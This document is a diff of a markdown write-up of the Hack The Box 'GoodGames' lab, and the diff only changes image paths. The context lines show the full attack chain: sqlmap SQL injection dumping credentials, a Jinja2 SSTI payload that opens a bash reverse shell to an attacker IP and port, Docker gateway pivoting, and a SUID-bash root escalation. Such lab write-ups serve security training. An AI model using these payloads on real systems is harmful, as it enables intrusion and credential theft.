@@ -18,7 +18,7 @@
 ```bash
 nmap -sC -sV -p- -T4 <TARGET_IP> -oN nmap_goodgames.txt
 ```
-![nmap_scan](/images/2.png)
+![nmap_scan](/images/goodgames/2.png)
 * **Port 80 (HTTP):** Werkzeug / Python Flask web application (`goodgames.htb`).
 
 ### Web & Subdomain Enumeration
@@ -30,22 +30,22 @@ Well, /login instantly caught attention.
 
 ### Step 1: SQL Injection & Credential Extraction
 * **Vulnerability:** Unsanitized user input in the `/login` POST parameter allowed UNION-based SQL injection.
-![sql_injection](/images/4.png)
-![sql_injection_burp](/images/3.png)
+![sql_injection](/images/goodgames/4.png)
+![sql_injection_burp](/images/goodgames/3.png)
 * **Exploitation:**
 ```bash
 # Extract database tables and administrative password hash
 sqlmap -r login_req.txt --dbs --batch
 ```
-![sqlmap_dbs](/images/6.png)
+![sqlmap_dbs](/images/goodgames/6.png)
 ```
 sqlmap -r login_req.txt -D main -T user --dump --batch
 ```
-![sqlmap_tables](/images/7.png)
+![sqlmap_tables](/images/goodgames/7.png)
 
 * **Result:** Recovered `admin` MD5 hash and cracked it (`[REDACTED_PASSWORD]`), granting access to `internal-administration.goodgames.htb`.
-![internal_site](/images/10.png)
-![internal_site_dashboard](/images/11.png)
+![internal_site](/images/goodgames/10.png)
+![internal_site_dashboard](/images/goodgames/11.png)
 
 ### Step 2: Python Flask / Jinja2 SSTI
 * **Vulnerability:** User profile fields inside the internal admin panel were rendered unsafely using Jinja2 templates.
@@ -53,7 +53,7 @@ sqlmap -r login_req.txt -D main -T user --dump --batch
 ```text
 {{7*7}}  --> Rendered as 49
 ```
-![ssti](/images/12.png)
+![ssti](/images/goodgames/12.png)
 * **Remote Code Execution Payload:**
 ```python
 {{ namespace.__init__.__globals__.os.popen("bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/<PORT> 0>&1'").read() }}
@@ -65,8 +65,8 @@ here to acheive reverse shell we encode the shell in bases64 but why ?
 --> This is because some characters have special meanings to shells or can cause problems when passing commands through templates and intermediate interpreters.
 for example: ```bash -i >& /dev/tcp/10.10.14.23/4444 0>&1```, in this symbols like >, /,spaces contain shell descriptors and can interact with the filters and parsing roles.
 
-![ssti_to_rce](/images/13.png)
-![ssti_to_rce_](/images/14.png)
+![ssti_to_rce](/images/goodgames/13.png)
+![ssti_to_rce_](/images/goodgames/14.png)
 
 A directory list of user augustus home directory shows that instead of their name, the UID 1000
 is displayed as the owner for the available files and folders. This hints that the user's home
@@ -75,13 +75,13 @@ directory is mounted inside the docker container from the main system.
 * **Result:** Obtained an interactive shell as `root` inside the Docker container (`/.dockerenv` present).
 
  Checking ```mount``` we see that the user directory from the host is indeed mounted with read/write flag enabled.
- ![docker](/images/16.png)
+ ![docker](/images/goodgames/16.png)
 ---
 
 ## 4. Lateral Movement & Internal Network Pivoting
 * **Container Network Discovery:** Enumerated network interfaces (`ip a` / `ip route`) and discovered the Docker bridge gateway at `172.19.0.1` alongside a mounted host directory at `/home/augustus`.
-![lateral_movement_1](/images/17.png)
-![lateral_movement_2](/images/18.png)
+![lateral_movement_1](/images/goodgames/17.png)
+![lateral_movement_2](/images/goodgames/18.png)
 
 <b> So one question here, why to scan the docker bridge gateway instead of the container itself ?<b>
 The container might have limited access to the host's services, but the gateway address can expose services listening on the host-side bridge interface.
@@ -92,7 +92,7 @@ For example, you might discover:
 - Docker API (2375)
 - Other internal services
 and don't restrict to the container itself. The docker has its own network architecture.
-![docker_network](/images/images.png)
+![docker_network](/images/goodgames/images.png)
 
 Think in terms of three layers:
 | Layer | What to investigate |
@@ -104,7 +104,7 @@ Think in terms of three layers:
 The key is that the Docker gateway and the Docker container are two different network endpoints. Scanning the gateway does not directly enumerate the container's ports. It enumerates services reachable at the gateway's IP address.
 
 We use bash to scan the gateway because nmap is not installed in the system.
-![lateral_movement_3](/images/19.png)
+![lateral_movement_3](/images/goodgames/19.png)
 * **Lateral Movement to Host:**
 ```bash
 # Verified SSH access on the Docker host gateway using password reuse
@@ -125,12 +125,12 @@ cp /bin/bash /home/augustus/bash
 chown root:root /home/augustus/bash
 chmod 4755 /home/augustus/bash
 ```
-![priv_esc](/images/20.png)
+![priv_esc](/images/goodgames/20.png)
 ```
 # On the host (as augustus): execute the SUID binary with -p to preserve root privileges
 /home/augustus/bash -p
 ```
-![priv_esc](images/21.png)
+![priv_esc](images/goodgames/21.png)
 * **Result:** Escalated to `root` (`euid=0`) on the underlying host OS and retrieved `root.txt`.
 
 ---
